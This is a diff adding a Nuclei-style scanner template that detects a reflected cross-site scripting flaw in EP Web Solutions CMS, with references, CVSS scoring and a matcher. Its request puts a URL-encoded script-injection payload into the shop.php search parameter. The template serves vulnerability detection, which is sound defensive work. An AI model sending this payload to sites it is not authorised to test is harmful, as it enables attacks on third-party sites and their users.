@@ -1,0 +1,33 @@
+id: ep-web-cms-xss
+name: EP Web Solutions CMS - Cross Site Scripting
+author: r3Y3r53
+severity: medium
+description: Cross-site scripting is an attack in which an attacker injects malicious executable scripts into the code of a trusted application or website.
+tags:
+- xss
+- epweb
+- unauth
+- cms
+- vuln
+- nuclei
+references:
+- https://www.exploitalert.com/view-details.html?id=36197
+- https://cxsecurity.com/ascii/WLB-2020090139
+info:
+  cwe-id: CWE-80
+  cvss-score: 6.1
+  cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:C/C:L/I:L/A:N
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /shop.php?search=%22/%3E%3Cscript%3Ealert(document.domain)%3C/script%3E
+  redirects: false
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    condition: and
+    dsl:
+    - status_code == 200
+    - contains(content_type, "text/html")
+    - contains(body, "/><script>alert(document.domain)</script>") && contains(body, "EPweb")
